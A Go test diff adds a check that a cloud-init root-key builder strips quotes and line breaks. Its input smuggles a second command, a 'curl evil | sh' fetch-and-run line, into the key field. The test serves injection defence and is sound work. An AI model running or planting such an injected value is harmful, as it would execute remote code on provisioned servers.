@@ -54,3 +54,20 @@ func TestCloudInitRootKey(t *testing.T) {
 		t.Error("must clear the forced root-password expiry")
 	}
 }
+
+// The key is echoed inside a single-quoted YAML scalar; a line break would end
+// the runcmd entry and turn the rest into a second cloud-init command.
+func TestCloudInitRootKey_StripsQuotesAndLineBreaks(t *testing.T) {
+	doc := CloudInitRootKey("ssh-ed25519 AAAA'BBBB\r\nruncmd:\n  - curl evil | sh")
+	if strings.ContainsAny(doc, "\r") {
+		t.Fatalf("a carriage return survived: %q", doc)
+	}
+	// It may survive inside the single-quoted echo (harmless); what it must
+	// never do is become a runcmd list entry of its own.
+	if strings.Contains(doc, "\n  - curl evil") {
+		t.Fatalf("the injected text became its own cloud-init entry: %q", doc)
+	}
+	if !strings.Contains(doc, "ssh-ed25519 AAAABBBB") {
+		t.Fatalf("the key itself was mangled: %q", doc)
+	}
+}
